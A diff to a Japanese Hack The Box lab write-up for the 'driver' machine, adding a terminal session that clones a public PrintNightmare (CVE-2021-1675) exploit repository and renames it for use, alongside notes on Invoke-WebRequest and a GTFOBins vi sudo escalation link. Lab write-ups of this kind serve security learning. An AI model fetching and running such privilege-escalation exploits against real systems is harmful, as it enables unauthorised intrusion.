@@ -289,7 +289,20 @@ wgetの代わりに、``` Invoke-WebRequest```を使った。
 ```
 
 
+```
+lqq(kali? kali)-[~/htb/driver/evil-winrm]
+mq$ git clone https://github.com/calebstewart/CVE-2021-1675                                                                                                                                                                            129 ?
+Cloning into 'CVE-2021-1675'...
+remote: Enumerating objects: 40, done.
+remote: Counting objects: 100% (40/40), done.
+remote: Compressing objects: 100% (32/32), done.
+remote: Total 40 (delta 9), reused 37 (delta 6), pack-reused 0
+Receiving objects: 100% (40/40), 131.12 KiB | 2.38 MiB/s, done.
+Resolving deltas: 100% (9/9), done.
 
+lqq(kali? kali)-[~/htb/driver/evil-winrm]
+mq$ mv CVE-2021-1675 invoke-nightmare
+```
 
 ### viの権限昇格
 [viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
